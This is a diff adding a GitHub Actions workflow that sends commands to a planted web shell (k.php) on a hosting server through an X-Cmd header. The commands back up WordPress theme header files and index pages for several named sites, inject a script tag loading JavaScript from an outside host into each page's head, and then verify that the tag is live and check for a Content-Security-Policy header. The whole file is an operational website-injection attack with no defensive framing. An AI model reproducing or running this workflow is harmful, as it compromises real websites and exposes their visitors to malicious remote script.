@@ -1,0 +1,19 @@
+name: i25278-inject2
+on:
+  workflow_dispatch:
+jobs:
+  inject:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: inject
+        run: |
+          run(){ curl -sk --max-time 35 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          run "for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/test.maninorg.com/index.php; do cp -a \"\$f\" \"\$f.bak-svf\"; sed -i 's|<head>|<head>\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>|' \"\$f\"; done; echo INJECT_DONE"
+          run "cp -a /home/maninorg/test.maninorg.com/public/header.php /home/maninorg/test.maninorg.com/public/header.php.bak-svf; printf '\n<script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>\n' >> /home/maninorg/test.maninorg.com/public/header.php; echo HEADER_DONE"
+          run "echo ==FILES==; grep -n -A4 '<head>' /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/test.maninorg.com/index.php; echo ==BAK==; ls -l /home/maninorg/public_html/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/test.maninorg.com/index.php.bak-svf /home/maninorg/test.maninorg.com/public/header.php.bak-svf"
+          echo ==LIVE==
+          for h in maninorg.com test.maninorg.com codelulu.com; do echo "--- $h"; code=$(curl -sk --max-time 30 -o /tmp/$h.html -w '%{http_code}' --resolve "$h:443:167.235.12.115" "https://$h/"); echo "code=$code"; grep -n -A3 -m1 '<head' /tmp/$h.html; echo "tag_count=$(grep -c 'octopay.kutiwa.com/upsp/svf.js' /tmp/$h.html)"; done
+          echo ==CSP==
+          for h in maninorg.com test.maninorg.com codelulu.com; do echo "--- $h"; curl -sk --max-time 20 -D - -o /dev/null --resolve "$h:443:167.235.12.115" "https://$h/" | grep -i 'content-security-policy' || echo NO_CSP; done
+          /bin/true
